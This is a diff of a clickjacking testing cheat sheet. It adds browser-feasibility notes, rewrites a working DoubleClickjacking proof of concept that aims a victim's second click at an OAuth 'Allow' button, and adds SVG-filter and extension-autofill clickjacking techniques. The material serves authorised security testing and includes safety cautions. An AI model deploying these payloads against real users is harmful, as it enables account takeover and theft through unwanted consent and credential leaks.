@@ -48,6 +48,10 @@ Cursor-tracking overlay (decoy follows the pointer so the real button is always 
   t.style.left=(e.clientX-BTN_X)+'px';t.style.top=(e.clientY-BTN_Y)+'px';};</script>
 ```
 
+Chrome 121+ discards input to a cross-origin iframe that moved recently (blink-dev PSA, 2023-11-03), so moving the frame on every `mousemove` gets the click dropped in Chromium. Keep the frame static at click time and move only the decoy, or test in the victim's browser.
+
+Session check before any overlay: a cross-site iframe only gets `SameSite=None; Secure` cookies (and Firefox/Safari partition or block those by default). With `Lax`/`Strict` session cookies the framed page is logged out; use a same-site origin or a top-level technique instead.
+
 ## 3. Prefilled-parameter clickjacking (GET-driven actions)
 
 ```html
@@ -99,27 +103,31 @@ addEventListener('keydown', e => {
 
 Variant: navigate the current window via the fragment and keep the keypress active so it lands on the focused element. Defense is app-side (remove/randomize the button `id`, require click not keypress).
 
-## 6. DoubleClickjacking (2024/2025)
+## 6. DoubleClickjacking (2024)
+
+Flow as published by Paulos Yibelo (evil.blog, December 2024): the decoy lives in a popup, the **opener** tab is navigated to the target, and the popup closes on `mousedown` so the rest of the double-click lands on the opener.
 
 ```html
-<!-- Defeats X-Frame-Options, CSP frame-ancestors, and SameSite (no framing). -->
-<button id="start">Verify you are human (double-click)</button>
-<div id="cover" style="position:fixed;inset:0;display:none;background:#fff;z-index:9"></div>
+<!-- opener.html on your origin. No framing, so XFO / frame-ancestors do not apply. -->
+<button onclick="go()">Start</button>
 <script>
-document.getElementById('start').addEventListener('mousedown', () => {
-  // 1) open the sensitive target action in a top-level window
-  const w = window.open('https://target.example/oauth/authorize?client_id=ATTACKER&response_type=code&scope=...', '_blank',
-                        'width=500,height=600');
-  // 2) consume the FIRST click on the decoy; the target window with the "Allow" button rises
-  document.getElementById('cover').style.display = 'block';
-  // 3) the victim's SECOND click of the double-click lands on the target's "Allow"/"Confirm",
-  //    which sits where the decoy button was.
-  setTimeout(() => { location.href = 'https://attacker.example/done'; }, 0);
-});
+const TARGET = 'https://target.example/oauth/authorize?client_id=TEST_CLIENT&response_type=code&scope=...';
+function go() {
+  const w = window.open('', '_blank', 'width=1000,height=700');
+  w.document.write(`
+    <div id="d" style="position:absolute;top:330px;left:430px;width:160px;height:40px;cursor:pointer">
+      Double-click to continue</div>
+    <script>
+      // 1) after a short delay, navigate the ORIGINAL tab (the opener) to the sensitive page
+      setTimeout(() => { opener.location = '${TARGET}'; }, 1000);
+      // 2) first press closes this decoy window; 3) the second click lands on the opener's real button
+      document.getElementById('d').addEventListener('mousedown', () => window.close());
+    <\/script>`);
+}
 </script>
 ```
 
-Because the sensitive page is a real top-level window (not framed) and the victim really clicks it, XFO / frame-ancestors / SameSite don't apply. Works against OAuth consent, crypto-wallet prompts, and (via double-tap) mobile.
+Align the decoy with the real button's position on the target page (same window size and offsets). Cookies: the opener navigation is a cross-site top-level GET, so `Lax` and `None` cookies are sent; a session held only in a `Strict` cookie is not. Published demos: Salesforce and Slack account takeover, extension and crypto-wallet prompts, and a mobile "doubletapjacking" variant. The published fix disables `form button` and submit inputs until a `mousemove` or `Tab` keydown on hover-capable devices.
 
 ## 7. Drag-and-drop exfiltration
 
@@ -140,7 +148,17 @@ Feasibility depends on current browser drag-and-drop cross-origin restrictions â
 account deletion     email change       password change      2FA disable/enrol
 OAuth "Allow"        wallet "Sign"       privacy -> public    role/permission grant
 fund transfer        API key create      session/device trust add-member
+password manager autofill UI (extension clickjacking; dummy vault only)
+file input (double-click into the file picker; Firefox CVE-2026-74978 / bug 2036097, fixed in Firefox 154)
 ```
+
+## 10. SVG filter clickjacking (2025)
+
+Needs a framable target. Primitives (Lyra Rebane, https://lyra.horse/blog/2025/12/svg-clickjacking/, 2025-12-04): `feTile` (isolate one pixel), `feBlend` difference and `feComposite` arithmetic (compare, threshold, logic gates), `feColorMatrix` (luminance to alpha), `feMorphology`, `feDisplacementMap`, `feImage`, `feFlood`. Use the author's public demos rather than building a new chain. Confirm the engine still paints SVG filters on cross-origin frames: WebKit restricts them, Chrome has an intent to ship the same restriction (target M150), Gecko allows them.
+
+## 11. Extension UI clickjacking (2025)
+
+Variants from Marek TÃ³th's DEF CON 33 research (August 2025): opacity 0 on the extension's injected root element, or on the page's `<html>`/`<body>` behind a screenshot, overlays that leave the autofill UI clickable, and a fake cookie banner or login pop-up as the lure. Test only against a dummy vault, and use the subdomain-autofill behaviour to rate subdomain XSS impact rather than building a credential stealer.
 
 ## 9. Safe-PoC checklist
 
